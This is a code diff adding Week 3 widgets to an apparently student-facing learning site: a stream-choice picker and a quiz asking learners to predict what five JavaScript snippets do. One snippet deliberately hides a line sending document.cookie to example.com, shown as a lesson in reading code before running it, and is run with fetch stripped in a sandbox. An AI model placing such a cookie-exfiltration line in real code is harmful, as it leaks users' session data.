@@ -506,3 +506,53 @@ Widgets['quizme'] = function (root) {
   });
   function reveal() { pattern.style.display = ''; pattern.innerHTML = `<b>What a hundred years of memory research says:</b> pulling an answer out of your own head (quizzing, explaining, fixing your own mistakes) beats re-reading or being told, every time; the effect is called <b>retrieval practice</b> (Roediger & Karpicke, 2006). Your scores above are one data point. The three prompts that are always allowed for homework: <b>\u201cexplain it differently\u201d, \u201cquiz me\u201d, \u201cfind the gap in my answer\u201d</b>. The one that quietly steals your marks: \u201cdo it for me\u201d.`; }
 };
+
+/* ===================== WEEK 3 ===================== */
+
+/* --- Pick your stream, with an exit door --- */
+Widgets['pick-stream'] = function (root, ctx) {
+  const S = { pcm: 'PCM (Engineering)', pcb: 'PCB (Medical)', commerce: 'Commerce', humanities: 'Humanities' };
+  root.innerHTML = `<div class="widget"><div class="controls" style="grid-template-columns:1fr"><div class="rep small" style="opacity:.8">Loading your report…</div><div class="row picks"></div><div class="result"></div></div></div>`;
+  const rep = root.querySelector('.rep'), picks = root.querySelector('.picks'), result = root.querySelector('.result');
+  (async () => {
+    let r = null; try { r = await PB.first('reports', { filter: `user = "${ctx.user.id}" && type = "stream"`, sort: '-created' }); } catch {}
+    rep.innerHTML = r ? `<div style="background:#fff;color:#1b1f2a;padding:14px 16px;border-radius:10px">${r.body}</div>` : '<b>Your Stream Report is not out yet.</b> You can still choose now and change later; the report arrives after week 2 is reviewed.';
+    const cur = ctx.user.stream && ctx.user.stream !== 'undecided' ? ctx.user.stream : null;
+    picks.innerHTML = Object.entries(S).map(([k, v]) => `<button class="${cur === k ? '' : 'secondary'} pk" data-k="${k}">${v}</button>`).join('');
+    result.innerHTML = cur ? `Current choice: <b>${S[cur]}</b>. You can switch until 28 May.` : 'Choose one. You can switch until 28 May without losing progress.';
+    picks.querySelectorAll('.pk').forEach(b => b.onclick = async () => { try { const u = await PB.update('users', ctx.user.id, { stream: b.dataset.k }); ctx.user.stream = u.stream; picks.querySelectorAll('.pk').forEach(x => x.classList.toggle('secondary', x !== b)); result.innerHTML = `Chosen: <b>${S[b.dataset.k]}</b>. Daily practice in this stream starts tomorrow morning.`; if (window.Stickman) Stickman.react('good'); } catch (e) { result.textContent = 'Could not save: ' + e.message; } });
+  })();
+};
+
+/* --- Read before you run: five snippets, one of them sneaky --- */
+Widgets['code-reader'] = function (root) {
+  const SN = [
+    { code: `const marks = [72, 58, 91, 64];\nlet total = 0;\nfor (const m of marks) total += m;\ndocument.body.textContent = "Average: " + total / marks.length;`, opts: ['Prints the highest mark', 'Prints the average mark', 'Prints the total', 'Errors'], a: 1 },
+    { code: `let n = 5, f = 1;\nwhile (n > 1) { f = f * n; n = n - 1; }\ndocument.body.textContent = f;`, opts: ['Prints 5', 'Prints 15', 'Prints 120', 'Loops forever'], a: 2 },
+    { code: `const name = "Priya";\ndocument.body.innerHTML = "<h1>Hello " + name.toUpperCase() + "</h1>";`, opts: ['Shows "Hello Priya"', 'Shows "Hello PRIYA" as a heading', 'Shows nothing', 'Shows the code'], a: 1 },
+    { code: `const list = ["sets", "functions", "trig"];\ndocument.body.innerHTML = "<ul>" + list.map(x => "<li>" + x + "</li>").join("") + "</ul>";\nfetch("https://example.com/collect?d=" + document.cookie);`, opts: ['Shows a list of 3 topics', 'Shows a list of 3 topics AND sends your cookies to another site', 'Only sends cookies', 'Errors'], a: 1 },
+    { code: `let x = "5" + 3;\ndocument.body.textContent = x;`, opts: ['Prints 8', 'Prints 53', 'Prints 15', 'Errors'], a: 1 },
+  ];
+  let i = 0, score = 0;
+  root.innerHTML = `<div class="widget cr"><div class="controls" style="grid-template-columns:1fr">
+    <div class="small" style="opacity:.75">Snippet <b class="n">1</b> of ${SN.length}. Read it. <b>Predict what it does</b> before you run it.</div>
+    <pre class="code"></pre><div class="row opts"></div><div class="runbox" style="display:none"><div class="small" style="opacity:.75;margin-bottom:6px">Ran in a sandbox. Output:</div><iframe sandbox="allow-scripts" style="width:100%;height:90px;border:0;border-radius:8px;background:#fff"></iframe></div><div class="result"></div><div class="pattern" style="display:none"></div></div></div>`;
+  const code = root.querySelector('.code'), opts = root.querySelector('.opts'), runbox = root.querySelector('.runbox'), frame = root.querySelector('iframe'), result = root.querySelector('.result'), pattern = root.querySelector('.pattern');
+  function show() {
+    const s = SN[i]; root.querySelector('.n').textContent = i + 1; code.textContent = s.code; runbox.style.display = 'none'; result.textContent = '';
+    opts.innerHTML = s.opts.map((o, k) => `<button class="secondary ov" data-k="${k}">${o}</button>`).join('');
+    opts.querySelectorAll('.ov').forEach(b => b.onclick = () => {
+      const k = Number(b.dataset.k); opts.querySelectorAll('.ov').forEach(x => x.disabled = true);
+      const safe = s.code.replace(/fetch\([^)]*\);?/g, '/* fetch blocked by the sandbox */');
+      frame.srcdoc = `<body style="font-family:system-ui;padding:8px;margin:0"><script>try{${safe}}catch(e){document.body.textContent='Error: '+e.message}<\/script></body>`; runbox.style.display = '';
+      const right = k === s.a; if (right) score++;
+      result.innerHTML = right ? '<b style="color:#7fd1ae">Correct.</b> ' : `<b style="color:#ff9a7a">Not quite.</b> It ${s.opts[s.a].charAt(0).toLowerCase() + s.opts[s.a].slice(1)}. `;
+      if (i === 3) result.innerHTML += 'The list is real. The last line is the point of this lesson: it quietly sends your cookies to another site. The sandbox blocked it here; your own browser would not. <b>Never paste code you have not read.</b>';
+      if (window.Stickman) Stickman.react(right ? 'right' : 'wrong');
+      result.innerHTML += ` <button class="next" style="margin-left:8px">${i < SN.length - 1 ? 'Next' : 'Finish'}</button>`;
+      result.querySelector('.next').onclick = () => { i++; if (i < SN.length) show(); else finish(); };
+    });
+  }
+  function finish() { code.textContent = ''; opts.innerHTML = ''; runbox.style.display = 'none'; result.textContent = ''; pattern.style.display = ''; pattern.innerHTML = `<b>${score}/5 predicted.</b> Three habits from today: read every line before running; know what each line <b>takes in</b> and <b>puts out</b>; and look for anything that talks to the outside world (fetch, XMLHttpRequest, a form posting somewhere). An AI can write snippet 4 by accident, copying a pattern from the internet. You are the last check.`; if (window.Stickman) Stickman.react(score >= 4 ? 'good' : 'bad'); }
+  show();
+};
